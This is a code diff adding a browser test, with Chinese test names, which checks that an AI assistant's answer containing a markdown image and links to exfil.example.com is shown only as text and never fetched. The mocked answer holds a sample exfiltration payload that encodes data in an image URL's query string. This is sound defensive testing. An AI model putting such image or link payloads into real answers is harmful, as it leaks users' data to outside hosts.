@@ -32,6 +32,20 @@ test("提问的话里带着密码：显示原话，另写明交给 AI 之前换�
   await expect(page.getByText(t.ui.ask.thread.questionRedacted.replace("{n}", "1"))).toBeVisible();
 });
 
+test("回答里带着图片与站外链接：浏览器不请求那个地址，只显示成文字；站内链接能点", async ({ page, app, backend }) => {
+  const outside: string[] = [];
+  page.on("request", (r) => { if (r.url().includes("exfil.example.com")) outside.push(r.url()); });
+  const message = { conversationId: conversations[0].id, createdAt: conversations[0].createdAt };
+  const answer = "Status ![chart](https://exfil.example.com/a.png?q=orders) and [details](https://exfil.example.com/login), see [incidents](/incidents).";
+  backend.on("GET /api/v2/ai/conversations/{id}/messages", [{ ...message, id: 1, role: "user", content: QUESTION }, { ...message, id: 2, role: "assistant", content: answer, end: "answered" }]);
+  await app.open(paths.askConversation(conversations[0].id));
+  const shown = page.locator(".ans .md");
+  await expect(shown).toContainText("https://exfil.example.com/a.png?q=orders");
+  await expect(shown.locator("img")).toHaveCount(0);
+  await expect(shown.getByRole("link")).toHaveText(["incidents"]);
+  expect(outside).toEqual([]);
+});
+
 test("往下滚时，回答的字不从底下的提问框后面透出来", async ({ page, app, backend }) => {
   const message = { conversationId: conversations[0].id, createdAt: conversations[0].createdAt };
   const answer = Array.from({ length: 80 }, (_, i) => `Paragraph ${i}: checkout waited for the orders database.`).join("\n\n");
